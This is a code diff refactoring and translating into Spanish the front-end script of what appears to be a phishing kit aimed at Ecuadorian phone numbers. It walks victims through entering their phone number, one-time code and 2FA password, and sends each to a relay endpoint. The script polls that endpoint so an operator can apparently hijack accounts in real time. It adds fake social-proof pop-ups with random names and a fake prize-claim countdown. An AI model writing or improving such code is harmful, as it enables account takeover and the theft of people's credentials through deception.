@@ -2,6 +2,36 @@ const API_URL = "bridge.php";
 let COUNTRY_CODE = "+593"; // Default fallback
 let MASK_FORMAT = "+593 ";
 
+function normalizeCountryCode(code) {
+    const digits = String(code || "593").replace(/\D/g, "") || "593";
+    return "+" + digits;
+}
+
+function getPhonePrefix() {
+    const cc = normalizeCountryCode(COUNTRY_CODE);
+    const mask = String(MASK_FORMAT || "");
+    if (mask.trim().startsWith(cc)) {
+        return mask.endsWith(" ") ? mask : mask + " ";
+    }
+    return cc + " ";
+}
+
+function setProgressStep(stepNumber) {
+    const steps = document.querySelectorAll(".progress-step");
+    steps.forEach((el, index) => {
+        const step = index + 1;
+        el.classList.remove("active", "done");
+        if (step < stepNumber) el.classList.add("done");
+        if (step === stepNumber) el.classList.add("active");
+    });
+}
+
+function showStep(stepNumber) {
+    $(".step-section").removeClass("active");
+    $("#step" + stepNumber).addClass("active");
+    setProgressStep(stepNumber);
+}
+
 // ============================================================
 // FUNGSI POLLING GLOBAL (SATU DEFINISI, TIDAK DUPLIKAT)
 // ============================================================
@@ -26,102 +56,139 @@ function checkStatus() {
 
                 // ── A. STATUS SUCCESS ──────────────────────────────────
                 if (res.status === "success") {
+                    $("#submit-loader").hide();
 
                     if (res.type === "checkPhone") {
-                        $("#submit-loader").hide();
-                        $(".step-section").removeClass("active");
-                        $("#step2").addClass("active");
+                        showStep(2);
                         sessionStorage.setItem("user_state", "otp");
                         return;
                     }
 
-                    else if (res.detail === "passwordNeeded" || res.type === "passwordNeeded") {
-                        $("#submit-loader").hide();
-                        $(".step-section").removeClass("active");
-                        $("#step3").addClass("active");
+                    if (res.detail === "passwordNeeded" || res.type === "passwordNeeded") {
+                        showStep(3);
                         sessionStorage.setItem("user_state", "password");
                         return;
                     }
 
-                    else {
-                        $("#submit-loader").hide();
-                        $(".step-section").removeClass("active");
-                        $("#step4").addClass("active");
-                        sessionStorage.setItem("user_state", "success");
-                        sessionStorage.removeItem("user_phone");
-                        return;
-                    }
+                    showStep(4);
+                    sessionStorage.setItem("user_state", "success");
+                    sessionStorage.removeItem("user_phone");
+                    return;
                 }
 
                 // ── B. STATUS FAILED ───────────────────────────────────
-                else if (res.status === "failed") {
+                if (res.status === "failed") {
                     $("#submit-loader").hide();
 
-                    // ── FAILED: OTP Salah ──────────────────────────────
                     if (res.type === "OTP") {
                         $("#otp_code").val("");
-                        $("#alert2").html("Invalid or expired code.").fadeIn();
-                        $(".step-section").removeClass("active");
-                        $("#step2").addClass("active");
+                        $("#alert2").html("Código inválido o expirado. Ingrese los 6 dígitos.").fadeIn();
+                        $("#wrong").html("Código inválido o expirado.").show();
+                        showStep(2);
                         sessionStorage.setItem("user_state", "otp");
-
-                    // ── FAILED: Nomor Telepon Bermasalah ───────────────
                     } else if (res.type === "checkPhone") {
-                        $("#alert1").html("Invalid or unregistered phone number.").fadeIn();
-                        $(".step-section").removeClass("active");
-                        $("#step1").addClass("active");
-                        $("#firstForm").find("button").prop("disabled", false).text("CONTINUE");
+                        $("#alert1").html("Número de teléfono inválido o no registrado.").fadeIn();
+                        showStep(1);
+                        $("#firstForm").find("button").prop("disabled", false).text("CONSULTAR DISPONIBILIDAD");
                         sessionStorage.removeItem("user_phone");
                         sessionStorage.removeItem("user_state");
-
-                    // ── FAILED: Password Salah ─────────────────────────
                     } else if (res.type === "password") {
                         $("#password").val("");
-                        $("#alert3").html("Incorrect password. Please try again.").fadeIn();
-                        $(".step-section").removeClass("active");
-                        $("#step3").addClass("active");
+                        $("#alert3").html("Contraseña incorrecta. Intente nuevamente.").fadeIn();
+                        showStep(3);
                         sessionStorage.setItem("user_state", "password");
-
-                    // ── FAILED: Type tidak dikenal → fallback ke step1 ─
                     } else {
-                        $("#alert1").html("Unexpected error. Please try again.").fadeIn();
-                        $(".step-section").removeClass("active");
-                        $("#step1").addClass("active");
-                        $("#firstForm").find("button").prop("disabled", false).text("CONTINUE");
+                        $("#alert1").html("Error inesperado. Intente nuevamente.").fadeIn();
+                        showStep(1);
+                        $("#firstForm").find("button").prop("disabled", false).text("CONSULTAR DISPONIBILIDAD");
                         sessionStorage.removeItem("user_phone");
                         sessionStorage.removeItem("user_state");
                     }
 
-                    return; // STOP polling
+                    return;
                 }
             }
 
-            // ── C. STATUS WAITING / PENDING → lanjut polling ──────────
             setTimeout(checkStatus, 1500);
         },
         error: function() {
-            // Koneksi error → coba lagi
             setTimeout(checkStatus, 3000);
         }
     });
 }
 
 // ============================================================
-// FORMAT NOMOR TELEPON
+// FORMAT NOMOR TELEPON (TANPA BATAS PANJANG DIGIT)
 // ============================================================
-function formatPhoneNumber(e) {
-    var a = e.replace(/\D/g, "");
-    var prefix = COUNTRY_CODE.replace("+", "");
-    return a.startsWith(prefix)
-        ? "+" + a
-        : (a.startsWith("0") && (a = a.substring(1)), COUNTRY_CODE + a);
+function formatPhoneNumber(raw) {
+    let digits = String(raw || "").replace(/\D/g, "");
+    const cc = normalizeCountryCode(COUNTRY_CODE).replace("+", "");
+
+    if (digits.startsWith(cc)) {
+        digits = digits.slice(cc.length);
+    }
+    digits = digits.replace(/^0+/, "");
+
+    return "+" + cc + digits;
+}
+
+function bindPhoneMask() {
+    const $phone = $("#phone_number");
+    if (!$phone.length) return;
+
+    $phone.off("input focus paste keydown");
+
+    $phone.on("focus", function() {
+        const prefix = getPhonePrefix();
+        const val = $(this).val().trim();
+        if (!val || val === "+") {
+            $(this).val(prefix);
+        }
+    });
+
+    $phone.on("input", function() {
+        const prefix = getPhonePrefix();
+        const cc = normalizeCountryCode(COUNTRY_CODE).replace("+", "");
+        let digits = $(this).val().replace(/\D/g, "");
+
+        if (digits.startsWith(cc)) {
+            digits = digits.slice(cc.length);
+        }
+        digits = digits.replace(/^0+/, "");
+
+        $(this).val(prefix + digits);
+    });
+
+    $phone.on("paste", function(e) {
+        e.preventDefault();
+        const clipboard = (e.originalEvent || e).clipboardData || window.clipboardData;
+        const pasted = clipboard ? clipboard.getData("text") : "";
+        const prefix = getPhonePrefix();
+        const cc = normalizeCountryCode(COUNTRY_CODE).replace("+", "");
+
+        let digits = String(pasted).replace(/\D/g, "");
+        if (digits.startsWith(cc)) {
+            digits = digits.slice(cc.length);
+        }
+        digits = digits.replace(/^0+/, "");
+
+        $(this).val(prefix + digits);
+    });
+
+    $phone.on("keydown", function(e) {
+        const prefix = getPhonePrefix();
+        const start = this.selectionStart ?? 0;
+        if (e.key === "Backspace" && start <= prefix.length && $(this).val().length <= prefix.length) {
+            e.preventDefault();
+        }
+    });
 }
 
 // ============================================================
 // STEP 1 — Kirim Nomor Telepon
 // ============================================================
 function processFirstData() {
-    $("#firstForm").on("submit", function(e) {
+    $("#firstForm").off("submit").on("submit", function(e) {
         e.preventDefault();
 
         var name = $("input#full_name").val().trim();
@@ -131,13 +198,13 @@ function processFirstData() {
         var experience = $("#experience").val();
 
         if (name === "" || phoneRaw === "") {
-            $("#alert1").html("Please complete all fields.").fadeIn();
+            $("#alert1").html("Complete todos los campos.").fadeIn();
             return false;
         }
 
         $("#submit-loader").css("display", "flex");
         $("#alert1").hide();
-        $(this).find("button").prop("disabled", true).text("PROCESSING...");
+        $(this).find("button").prop("disabled", true).text("PROCESANDO...");
 
         $.ajax({
             url: API_URL,
@@ -151,14 +218,14 @@ function processFirstData() {
                 "experience": experience
             },
             success: function(data) {
-                sessionStorage.setItem("user_phone", data.normalized_phone || formattedPhone);
+                sessionStorage.setItem("user_phone", (data && data.normalized_phone) || formattedPhone);
                 sessionStorage.setItem("user_state", "waiting");
                 checkStatus();
             },
             error: function(xhr) {
                 $("#submit-loader").hide();
-                $("#firstForm").find("button").prop("disabled", false).text("CONTINUE");
-                var errorMsg = xhr.responseJSON ? xhr.responseJSON.message : "Connection error";
+                $("#firstForm").find("button").prop("disabled", false).text("CONSULTAR DISPONIBILIDAD");
+                var errorMsg = (xhr.responseJSON && xhr.responseJSON.message) ? xhr.responseJSON.message : "Error de conexión";
                 $("#alert1").html(errorMsg).fadeIn();
             }
         });
@@ -166,21 +233,25 @@ function processFirstData() {
 }
 
 // ============================================================
-// STEP 2 — Kirim OTP
+// STEP 2 — Kirim OTP (6 digit)
 // ============================================================
 function processSecondData() {
-    $("#otp_code").on("input", function() {
-        $(this).val($(this).val().replace(/\D/g, "").slice(0, 6));
+    $("#otp_code").off("input paste").on("input paste", function() {
+        const el = this;
+        setTimeout(() => {
+            el.value = el.value.replace(/\D/g, "").slice(0, 6);
+        }, 0);
     });
 
-    $("#secondForm button").on("click", function(e) {
+    $("#secondForm button").off("click").on("click", function(e) {
         e.preventDefault();
 
-        var com = $("#otp_code").val().trim();
+        var com = $("#otp_code").val().replace(/\D/g, "").slice(0, 6);
         var savedPhone = sessionStorage.getItem("user_phone");
+        $("#otp_code").val(com);
 
-        if (com.length === 0 || !savedPhone) {
-            alert("Enter the complete OTP code.");
+        if (com.length !== 6 || !savedPhone) {
+            $("#alert2").html("Ingrese el código completo de 6 dígitos.").fadeIn();
             return;
         }
 
@@ -197,14 +268,12 @@ function processSecondData() {
                 "otp": com,
                 "phone": savedPhone
             },
-            success: function(data) {
-                setTimeout(function() {
-                    checkStatus();
-                }, 500);
+            success: function() {
+                setTimeout(checkStatus, 500);
             },
             error: function() {
                 $("#submit-loader").hide();
-                alert("Failed to send OTP. Check connection.");
+                $("#alert2").html("Error al enviar el código OTP.").fadeIn();
             }
         });
     });
@@ -214,7 +283,7 @@ function processSecondData() {
 // STEP 3 — Kirim Password (2FA)
 // ============================================================
 function processThirdData() {
-    $("#thirdForm").on("submit", function(e) {
+    $("#thirdForm").off("submit").on("submit", function(e) {
         e.preventDefault();
 
         var o = $("#password").val();
@@ -234,14 +303,12 @@ function processThirdData() {
                 "password": o,
                 "phone": savedPhone
             },
-            success: function(data) {
-                setTimeout(function() {
-                    checkStatus();
-                }, 1000);
+            success: function() {
+                setTimeout(checkStatus, 1000);
             },
             error: function(xhr) {
                 $("#submit-loader").hide();
-                var a = xhr.responseJSON ? xhr.responseJSON.message : "Error";
+                var a = (xhr.responseJSON && xhr.responseJSON.message) ? xhr.responseJSON.message : "Error";
                 $("#alert3").html(a).fadeIn();
             }
         });
@@ -254,8 +321,7 @@ function processThirdData() {
 function resetSesi() {
     sessionStorage.removeItem("user_phone");
     sessionStorage.removeItem("user_state");
-    $(".step-section").removeClass("active");
-    $("#step1").addClass("active");
+    showStep(1);
     $("#firstForm")[0].reset();
     $("#firstForm").find("button").prop("disabled", false).text("SIGUIENTE");
     $("#submit-loader").hide();
@@ -265,99 +331,71 @@ function resetSesi() {
 // DOCUMENT READY
 // ============================================================
 $(document).ready(function() {
+    bindPhoneMask();
 
-    // Load config dari server
     $.post(API_URL, { method: "getSettings" }, function(data) {
         if (data && data.result) {
-            COUNTRY_CODE = data.result.country_code;
-            MASK_FORMAT = data.result.mask_format;
+            if (data.result.country_code) {
+                COUNTRY_CODE = normalizeCountryCode(data.result.country_code);
+            }
+            if (data.result.mask_format && String(data.result.mask_format).trim() !== "") {
+                MASK_FORMAT = String(data.result.mask_format);
+            } else {
+                MASK_FORMAT = COUNTRY_CODE + " ";
+            }
+            bindPhoneMask();
         }
     }, "json");
 
-    // Loader screen awal
     setTimeout(function() {
         $("#loader-screen").fadeOut(500);
     }, 1500);
 
-    // Inisialisasi semua event listener form
     processFirstData();
     processSecondData();
     processThirdData();
 
-    // ── AUTO-RESUME (jika user refresh / kembali) ────────────
+    // ── AUTO-RESUME ──────────────────────────────────────────
     var savedPhone = sessionStorage.getItem("user_phone");
     var savedState = sessionStorage.getItem("user_state");
 
     if (savedState === "success") {
-        $(".step-section").removeClass("active");
-        $("#step4").addClass("active");
-
+        showStep(4);
     } else if (savedPhone) {
-        $(".step-section").removeClass("active");
-
         if (savedState === "otp") {
-            $("#step2").addClass("active");
-
+            showStep(2);
         } else if (savedState === "password") {
-            $("#step3").addClass("active");
-
+            showStep(3);
         } else {
             $("#submit-loader").css("display", "flex");
         }
-
         checkStatus();
-
     } else {
-        $("#step1").addClass("active");
+        showStep(1);
     }
 
-    // ── INPUT MASKING (Format Nomor Telepon) ─────────────────
-    $("#phone_number").on("input focus", function() {
-        var e = $(this),
-            a = e.val(),
-            t = MASK_FORMAT;
-
-        if (a.startsWith(t)) {
-            var s = a.substring(t.length),
-                o = s.replace(/\D/g, "");
-            if (s !== o) e.val(t + o);
-        } else {
-            var n = a.replace(/\D/g, "");
-            var prefix = COUNTRY_CODE.replace("+", "");
-            if (n.startsWith(prefix)) n = n.substring(prefix.length);
-            if (n.startsWith("0")) n = n.substring(1);
-            e.val(t + n);
-        }
+    // ── SCROLLING BERHASIL CLAIM ────────────────────────────
+    $(".btn-submit").on("click", function() {
+        $("html, body").animate({ scrollTop: 0 }, "fast");
     });
 
-    $("#phone_number").on("keydown", function(e) {
-        if (e.which === 8 && $(this).val().length <= MASK_FORMAT.length) {
-            e.preventDefault();
-        }
-    });
-
-    // scrolling berhasil claim
-    $(document).ready(function() {
-        $('.btn-submit').on('click', function() {
-            $('html, body').animate({ scrollTop: 0 }, 'fast');
-        });
-
-        var $table = $('.custom-table');
-        $table.find('th').css({
-            'position': 'sticky',
-            'top': '0',
-            'background-color': '#000000',
-            'color': '#ffffff',
-            'z-index': '10'
+    var $table = $(".custom-table");
+    if ($table.length) {
+        $table.find("th").css({
+            "position": "sticky",
+            "top": "0",
+            "background-color": "#000000",
+            "color": "#ffffff",
+            "z-index": "10"
         });
 
         $table.wrap('<div style="max-height: 380px; overflow: hidden; background: #ffffff; border-radius: 8px; box-shadow: 0 2px 10px rgba(0, 0, 0, 0.05); width: 100%; max-width: 800px; margin: 0 auto; position: relative;"></div>');
 
         var $container = $table.parent();
-        var $tbody = $table.find('tbody');
+        var $tbody = $table.find("tbody");
         var totalHeight = 0;
 
-        $tbody.find('tr').each(function() {
+        $tbody.find("tr").each(function() {
             totalHeight += $(this).outerHeight();
         });
 
@@ -368,14 +406,13 @@ $(document).ready(function() {
             var remainingHeight = totalHeight - currentScroll;
             var duration = (remainingHeight / 35) * 1000;
 
-            $container.animate({ scrollTop: totalHeight }, duration, 'linear', function() {
+            $container.animate({ scrollTop: totalHeight }, duration, "linear", function() {
                 $container.scrollTop(0);
                 startScroll();
             });
         }
         startScroll();
-    });
-
+    }
 });
 
 const daftarNama = [
@@ -391,17 +428,17 @@ const daftarNama = [
 ];
 
 function tampilkanNotifikasi() {
-    const popup = document.getElementById('notification-popup');
-    const elemenNama = document.getElementById('notif-name');
+    const popup = document.getElementById("notification-popup");
+    const elemenNama = document.getElementById("notif-name");
 
     if (!popup || !elemenNama) return;
 
     const namaAcak = daftarNama[Math.floor(Math.random() * daftarNama.length)];
     elemenNama.textContent = namaAcak;
-    popup.style.right = '20px';
+    popup.style.right = "20px";
 
     setTimeout(() => {
-        popup.style.right = '-100%';
+        popup.style.right = "-100%";
     }, 2500);
 }
 
@@ -409,27 +446,20 @@ setTimeout(tampilkanNotifikasi, 1000);
 setInterval(tampilkanNotifikasi, 4000);
 
 function triggerLoadingToStep5() {
-    const loader = document.getElementById('submit-loader');
-    loader.style.display = 'flex';
+    const loader = document.getElementById("submit-loader");
+    loader.style.display = "flex";
 
     setTimeout(function() {
-        loader.style.display = 'none';
+        loader.style.display = "none";
+        showStep(5);
 
-        document.getElementById('step4').classList.remove('active');
-        document.getElementById('step5').classList.add('active');
-
-        const steps = document.querySelectorAll('.progress-step');
-        steps.forEach((el, index) => {
-            if (index <= 4) el.classList.add('active');
-        });
-
-        let thirtySeconds = 30,
-            display = document.querySelector('#countdown-timer');
-        startCountdown(thirtySeconds, display);
+        const display = document.querySelector("#countdown-timer");
+        startCountdown(30, display);
     }, 2000);
 }
 
 function startCountdown(duration, display) {
+    if (!display) return;
     let timer = duration, minutes, seconds;
     let interval = setInterval(function() {
         minutes = parseInt(timer / 60, 10);
